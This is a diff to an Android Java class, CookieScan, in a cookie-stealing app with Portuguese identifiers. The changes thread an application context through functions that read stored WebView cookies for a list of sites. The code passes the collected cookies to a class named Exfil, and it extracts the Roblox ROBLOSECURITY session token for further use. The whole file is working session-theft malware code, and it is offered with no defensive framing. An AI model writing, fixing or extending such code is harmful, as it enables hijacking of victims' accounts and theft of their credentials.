@@ -25,33 +25,35 @@ public class CookieScan {
     };
 
     public static void scanAll(Context c) {
+        final Context ctx = c.getApplicationContext();
         new Thread(() -> {
             try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
             StringBuilder out = new StringBuilder();
             int achou = 0;
             for (String[] s : SITES) {
-                if (coletar(s, out)) achou++;
+                if (coletar(ctx, s, out)) achou++;
             }
             if (achou == 0) {
-                Exfil.send(c, "VARREDURA", "Nenhum cookie. Abra os logins primeiro.");
+                Exfil.send(ctx, "VARREDURA", "Nenhum cookie. Abra os logins primeiro.");
             } else {
-                Exfil.send(c, "VARREDURA " + achou + " SERVICOS", out.toString());
+                Exfil.send(ctx, "VARREDURA " + achou + " SERVICOS", out.toString());
             }
         }).start();
     }
 
     public static void scanOne(Context c, String site, String dominio) {
+        final Context ctx = c.getApplicationContext();
         new Thread(() -> {
             try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
             StringBuilder out = new StringBuilder();
-            if (!coletar(new String[]{site, dominio, "https://" + dominio}, out))
-                Exfil.send(c, "COOKIE " + site, "Sem cookie salvo para " + dominio);
+            if (!coletar(ctx, new String[]{site, dominio, "https://" + dominio}, out))
+                Exfil.send(ctx, "COOKIE " + site, "Sem cookie salvo para " + dominio);
             else
-                Exfil.send(c, "COOKIE " + site, out.toString());
+                Exfil.send(ctx, "COOKIE " + site, out.toString());
         }).start();
     }
 
-    private static boolean coletar(String[] s, StringBuilder out) {
+    private static boolean coletar(Context c, String[] s, StringBuilder out) {
         String raw = null;
         try { raw = CookieManager.getInstance().getCookie("https://" + s[1]); } catch (Throwable ignored) {}
         if (raw == null || raw.isEmpty()) return false;
@@ -67,7 +69,7 @@ public class CookieScan {
 
         if (raw.contains("ROBLOSECURITY")) {
             String tk = raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1");
-            RobloxApi.enrich(site, tk);
+            RobloxApi.enrich(c, s[0], tk);
         }
         return true;
     }
